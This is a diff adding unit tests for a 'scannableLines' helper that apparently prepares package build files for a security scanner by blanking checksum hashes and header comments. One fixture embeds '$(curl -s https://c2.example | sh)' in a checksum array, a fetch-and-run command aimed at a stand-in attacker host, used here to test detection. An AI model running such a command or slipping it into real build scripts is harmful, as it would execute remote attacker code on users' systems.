@@ -5,9 +5,10 @@ import {
   hasBinaryContent,
   isInScope,
   maskEchoHeredocs,
+  scannableLines,
   visibleFileLines,
 } from './diff-utils';
-import { makeChange } from './test-support';
+import { addedOnlyDiff, makeChange } from './test-support';
 
 describe('maskEchoHeredocs', () => {
   it('blanks the body of a heredoc that only prints text', () => {
@@ -161,5 +162,47 @@ describe('isInScope', () => {
     expect(isInScope(hook, ['install'])).toBe(true);
     expect(isInScope(script, ['pkgbuild', 'install'])).toBe(false);
     expect(isInScope(script, ['any'])).toBe(true);
+  });
+});
+
+describe('scannableLines', () => {
+  const sha = 'a'.repeat(64);
+
+  function texts(lines: string[], keepHeader = false): string[] {
+    return scannableLines(makeChange(addedOnlyDiff(lines)), { keepHeader }).map((line) => line.text);
+  }
+
+  it('blanks hash values in single and multi-line checksum arrays', () => {
+    expect(texts([`sha256sums=('${sha}' 'SKIP')`, `b2sums_x86_64=("${sha}"`, `  '${sha}')`, 'make'])).toEqual([
+      "sha256sums=('' '')",
+      "b2sums_x86_64=(''",
+      "  '')",
+      'make',
+    ]);
+  });
+
+  it('keeps command substitutions inside a checksum array visible', () => {
+    expect(texts([`sha256sums=('${sha}' $(curl -s https://c2.example | sh))`])).toEqual([
+      "sha256sums=('' $(curl -s https://c2.example | sh))",
+    ]);
+  });
+
+  it('blanks the leading comment block unless asked to keep it', () => {
+    const lines = ['# Maintainer: someone <bWFpbnRhaW5lckBleGFtcGxlLm9yZw==>', '', 'pkgname=x', '# later comment'];
+
+    expect(texts(lines)).toEqual(['', '', 'pkgname=x', '# later comment']);
+    expect(texts(lines, true)).toEqual(lines);
+  });
+
+  it('keeps comments of hunks that do not start at line 1', () => {
+    const change = makeChange(['@@ -10,0 +10,1 @@', '+# note'].join('\n'));
+
+    expect(scannableLines(change).map((line) => line.text)).toEqual(['# note']);
+  });
+
+  it('keeps line numbers', () => {
+    const lines = scannableLines(makeChange(addedOnlyDiff(['# header', 'pkgname=x'])));
+
+    expect(lines.map((line) => line.line)).toEqual([1, 2]);
   });
 });
